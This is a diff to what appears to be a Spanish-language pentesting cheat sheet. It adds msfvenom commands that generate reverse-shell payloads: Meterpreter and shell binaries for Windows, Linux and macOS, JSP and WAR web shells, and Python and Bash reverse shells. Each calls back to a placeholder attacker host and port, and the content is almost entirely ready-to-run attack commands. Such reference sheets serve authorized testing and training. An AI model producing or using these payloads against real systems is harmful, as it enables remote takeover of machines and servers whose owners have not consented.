@@ -4,6 +4,29 @@
 ```
 msfvenom -l payloads
 ```
+
+### Payloads de binarios
+
+* Windows
+
+```
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=X.X.X.X LPORT=YYYY -f exe > shell.exe
+```
+
+* Linux
+
+```
+msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=X.X.X.X LPORT=YYYY -f elf > shell.elf
+```
+
+* Mac
+
+```
+msfvenom -p osx/x86/shell_reverse_tcp LHOST=X.X.X.X LPORT=YYYY -f macho > shell.macho
+```
+
+### Web payloads
+
 * Shell en ASP
 
 ```
@@ -13,4 +36,30 @@ msfvenom -p windows/meterpreter/reverse_tcp LHOST=X.X.X.X LPORT=YYYY -f asp > sh
 
 ```
 msfvenom -p php/meterpreter/reverse_tcp LHOST=X.X.X.X LPORT=YYYY -e php/base64 -f raw > shell.php
+```
+
+* Shell en JSP
+
+```
+msfvenom -p java/jsp_shell_reverse_tcp LHOST=X.X.X.X LPORT=YYYY -f raw > shell.jsp
+```
+
+* Shell en WAR
+
+```
+msfvenom -p java/jsp_shell_reverse_tcp LHOST=X.X.X.X LPORT=YYYY -f war > shell.war
+```
+
+### Scripting
+
+* Shell en Python
+
+```
+msfvenom -p cmd/unix/reverse_python LHOST=X.X.X.X LPORT=YYYY -f raw > shell.py
+```
+
+* Shell en Bash
+
+```
+msfvenom -p cmd/unix/reverse_bash LHOST=X.X.X.X LPORT=YYYY -f raw > shell.sh
 ```
